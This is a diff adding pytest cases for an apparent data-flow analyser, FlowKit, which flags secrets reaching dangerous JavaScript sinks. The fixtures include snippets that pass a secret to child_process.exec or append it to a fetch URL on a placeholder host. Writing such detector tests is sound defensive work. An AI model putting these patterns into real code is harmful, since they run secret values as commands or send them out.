@@ -1042,3 +1042,41 @@ class TestSinkShapes:
     )
     def test_each_shape_is_its_sink(self, call: str, sink: str) -> None:
         assert sink in {kind for _, kind, _ in FlowKit.flows(self.SECRET + call)}
+
+
+class TestBindingShapes:
+    SECRET = TestSinkShapes.SECRET
+
+    @pytest.mark.parametrize(
+        ("call", "sink"),
+        [
+            ('const cp = require("child_process");\ncp?.exec(s);', "process"),
+            ('const cp = require("child_process");\ncp?.exec?.(s);', "process"),
+            ('require("child_process")?.exec(s);', "process"),
+            ('fetch?.("https://h.invalid/" + s);', "request"),
+            ('const cp = require("child_process");\ncp["exec"](s);', "process"),
+            ('const cp = require("child_process");\ncp?.["exec"](s);', "process"),
+            ('require("child_process")["exec"](s);', "process"),
+        ],
+    )
+    def test_an_optional_chain_is_the_call_it_makes(self, call: str, sink: str) -> None:
+        assert sink in {kind for _, kind, _ in FlowKit.flows(self.SECRET + call)}
+
+    def test_nullish_and_logical_assignments_carry_the_value(self) -> None:
+        text = self.SECRET + (
+            'let a; a ??= s; let b = null; b ||= a; let c = b ?? "x";\n'
+            'require("child_process").exec(c);\n'
+        )
+        assert "process" in {kind for _, kind, _ in FlowKit.flows(text)}
+
+    def test_a_ternary_over_a_decimal_is_not_an_access(self) -> None:
+        text = self.SECRET + 'const n = s ?.5:1;\nrequire("child_process").exec(s);\n'
+        assert "process" in {kind for _, kind, _ in FlowKit.flows(text)}
+
+    @pytest.mark.parametrize(
+        "broken",
+        ["const { a, b = s;\n", '"x" += s;\n', "(f())[0] = s;\n", "a.b().c = s;\n"],
+    )
+    def test_a_binding_it_cannot_read_leaves_the_rest_read(self, broken: str) -> None:
+        text = self.SECRET + broken + 'require("child_process").exec(s);\n'
+        assert "process" in {kind for _, kind, _ in FlowKit.flows(text)}
